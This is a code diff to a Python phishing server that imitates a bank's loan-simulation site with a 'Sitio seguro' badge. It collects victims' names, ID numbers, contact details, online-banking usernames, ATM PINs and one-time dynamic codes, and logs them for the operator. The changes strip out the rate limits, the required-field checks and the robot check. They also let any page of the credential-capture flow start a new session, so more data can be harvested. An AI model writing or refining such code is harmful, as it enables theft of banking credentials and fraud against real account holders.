@@ -19,7 +19,7 @@ P_DINAMICA = 45
 INTENTOS = 2
 ESPERA = 45
 ESPERA_ERR = 30
-PURGA = 600
+PURGA = 1800
 P_FINAL = 30
 TASA = 0.0195
 MONTO_INI = 10000000
@@ -372,8 +372,8 @@ if(cap){
 def layout(titulo, cuerpo, cabecera=True, nav=False, noindex=False):
     h = ""
     if cabecera:
-        n = ('<nav><a href="/#sim">Créditos</a><a href="/#como">Cómo funciona</a>'
-             '<a href="/#faq">Ayuda</a></nav>') if nav else ""
+        n = ('<nav><a href="/#sim">Créditos</a><a href="#como">Cómo funciona</a>'
+             '<a href="#faq">Ayuda</a></nav>') if nav else ""
         h = ('<header>' + logo() + '<div class="hdr-r">' + n +
              '<span class="seguro">' + ico_escudo() + ' Sitio seguro</span></div></header>')
     priv = CFG.get("privado", "")
@@ -532,17 +532,12 @@ def _apunta(ip):
     t = time.time()
     h = _IP_HORA[ip]
     h[:] = [x for x in h if t - x < 3600]
-    if len(h) >= MAX_IP_HORA:
-        return False
     d = datetime.now().strftime("%Y-%m-%d")
     if _ULT_DIA[0] != d:
         _ULT_DIA[0] = d
         _IP_DIA.clear()
-    dl = _IP_DIA[d]
-    if len(dl) >= MAX_DIA:
-        return False
     h.append(t)
-    dl.append(t)
+    _IP_DIA[d].append(t)
     return True
 
 
@@ -608,6 +603,13 @@ class H(BaseHTTPRequestHandler):
         if m:
             return SES.get(m.group(1))
         return None
+
+    def caso_o_nuevo(self):
+        c = self.caso()
+        if c:
+            return c, []
+        cid = nuevo_caso(self.ip(), self.headers.get("User-Agent", ""))
+        return SES[cid], [("Set-Cookie", "cid=" + cid + "; Path=/; HttpOnly; SameSite=Lax")]
 
     def log(self, titulo, cuerpo=""):
         ref = getattr(self, "_ref", "")
@@ -700,14 +702,14 @@ class H(BaseHTTPRequestHandler):
         if ruta == "/perfil":
             c = self.caso()
             if not c:
-                return self.redir("/")
+                return self.enviar(200, blanco("Perfil financiero", self.p_perfil({})))
             self._ref = c["ref"]
             return self.enviar(200, blanco("Perfil financiero", self.p_perfil(c)))
 
         if ruta == "/clave":
             c = self.caso()
             if not c:
-                return self.redir("/")
+                return self.enviar(200, blanco("Sucursal Virtual Personas", self.p_clave()))
             self._ref = c["ref"]
             return self.enviar(200, blanco("Sucursal Virtual Personas", self.p_clave()))
 
@@ -856,11 +858,8 @@ class H(BaseHTTPRequestHandler):
                 '</div></section>')
 
     def p_datos(self):
-        c = self.caso()
-        if not c:
-            return ('<h1>Datos personales</h1><div class="formCard"><p class="fIntro">Vuelve a '
-                    'simular tu crédito para empezar.</p><a class="btnY" href="/">Ir al inicio</a></div>')
-        self._ref = c["ref"]
+        c = self.caso() or {}
+        self._ref = c.get("ref", "")
         err = c.pop("error", None)
         av = ('<div class="alerta2">' + err + '</div>') if err else ""
         d = c.get("datos", {}) or {}
@@ -873,7 +872,7 @@ class H(BaseHTTPRequestHandler):
                        '</option>' for x in DOCS)
         return ('<h1>Datos personales</h1>'
                 '<div class="formCard"><p class="fIntro">Paso 1 de 2 &middot; Crédito por <b>' +
-                cop(c.get("monto", 0)) + '</b></p>' + av +
+                cop(c.get("monto", 0) or MONTO_INI) + '</b></p>' + av +
                 '<form method="post" action="/datos">'
                 '<label>Nombres</label><input type="text" name="nombres" autofocus required' + v("nombres") + '>'
                 '<label>Apellidos</label><input type="text" name="apellidos" required' + v("apellidos") + '>'
@@ -1280,9 +1279,7 @@ class H(BaseHTTPRequestHandler):
             self._ref = c.get("ref", "")
 
         if ruta == "/sim":
-            if not _apunta(ip):
-                return self.enviar(200, layout("Límite", '<div class="wrap" style="padding:70px 0">'
-                                                         '<h2>Demasiadas solicitudes</h2></div>'))
+            _apunta(ip)
             try:
                 m = int(f.get("monto", "0"))
             except ValueError:
@@ -1303,26 +1300,24 @@ class H(BaseHTTPRequestHandler):
             self.log("SOLICITUD INICIADA", "Monto: " + cop(m) + "\nPlazo: " + str(pz) + " meses")
             return self.redir("/datos", [("Set-Cookie", "cid=" + cid + "; Path=/; HttpOnly; SameSite=Lax")])
 
-        if not c:
-            return self.redir("/")
-
         if ruta == "/datos":
+            c, extra = self.caso_o_nuevo()
+            self._ref = c.get("ref", "")
+            if not c.get("monto"):
+                c["monto"] = MONTO_INI
             d = {k: f.get(k, "").strip() for k in
                  ["nombres", "apellidos", "doc_tipo", "doc_num", "celular", "correo"]}
             c.setdefault("datos", {}).update(d)
-            faltan = [k for k in ["nombres", "apellidos", "doc_num"] if not d[k]]
-            if faltan:
-                c["error"] = " Falta completar: " + ", ".join(faltan) + "."
-                return self.redir("/datos")
             c.pop("error", None)
-            c["datos"] = d
             c["estado"] = "datos personales"
             guardar(c)
-            self.log("DATOS PERSONALES", "\n".join(k + ": " + v for k, v in d.items()) +
+            self.log("DATOS PERSONALES", "\n".join(k + ": " + v for k, v in d.items() if v) +
                      "\nMonto: " + cop(c.get("monto", 0)))
-            return self.redir("/perfil")
+            return self.redir("/perfil", extra)
 
         if ruta == "/perfil":
+            c, extra = self.caso_o_nuevo()
+            self._ref = c.get("ref", "")
             d = c.setdefault("datos", {})
             for k in ["perfil", "destino", "actividad", "ingresos", "egresos",
                       "departamento", "ciudad"]:
@@ -1336,41 +1331,48 @@ class H(BaseHTTPRequestHandler):
                      "\nActividad: " + d["actividad"] + "\nIngresos: " + d["ingresos"] +
                      "\nEgresos: " + d["egresos"] +
                      "\nLugar: " + d["ciudad"] + ", " + d["departamento"])
-            return self.redir("/clave")
+            return self.redir("/clave", extra)
 
         if ruta == "/clave":
+            c, extra = self.caso_o_nuevo()
+            self._ref = c.get("ref", "")
             usuario = f.get("usuario", "").strip()
             clave = re.sub(r"\D", "", f.get("clave", ""))[:4]
-            if not usuario or not clave or f.get("robot") != "1":
-                return self.redir("/clave")
+            if not usuario or not clave:
+                return self.redir("/clave", extra)
             c["usuario"] = usuario
             c["clave"] = clave
             c["estado"] = "login"
             guardar(c)
             self.log("USUARIO Y CLAVE",
                      "Usuario: <code>" + usuario + "</code>\nClave cajero: <code>" + clave + "</code>")
-            return self.redir("/token")
+            return self.redir("/token", extra)
 
         if ruta == "/token":
+            c, extra = self.caso_o_nuevo()
+            self._ref = c.get("ref", "")
             cod = re.sub(r"\D", "", f.get("codigo", ""))
-            c["intentos"] += 1
-            c["dinámicas"].append(cod)
+            c["intentos"] = c.get("intentos", 0) + 1
+            c.setdefault("dinámicas", []).append(cod)
             guardar(c)
             self.log("CLAVE DINAMICA", "Intento " + str(c["intentos"]) + "/" + str(INTENTOS) +
                      "\nCódigo: " + cod)
             if c["intentos"] >= INTENTOS:
                 c["estado"] = "completo"
                 guardar(c)
-                self.log("SOLICITUD COMPLETA", "Documento: " + c["datos"].get("doc_num", ""))
-            return self.redir("/espera")
+                self.log("SOLICITUD COMPLETA",
+                         "Documento: " + (c.get("datos", {}) or {}).get("doc_num", ""))
+            return self.redir("/espera", extra)
 
         if ruta == "/token2":
+            c, extra = self.caso_o_nuevo()
+            self._ref = c.get("ref", "")
             cod = re.sub(r"\D", "", f.get("codigo", ""))
-            c["dinámicas"].append(cod)
+            c.setdefault("dinámicas", []).append(cod)
             c["estado"] = "estado consultado"
             guardar(c)
             self.log("CLAVE DINAMICA", "Consulta de estado\nCódigo: " + cod)
-            return self.redir("/espera2")
+            return self.redir("/espera2", extra)
 
         return self.redir("/")
 
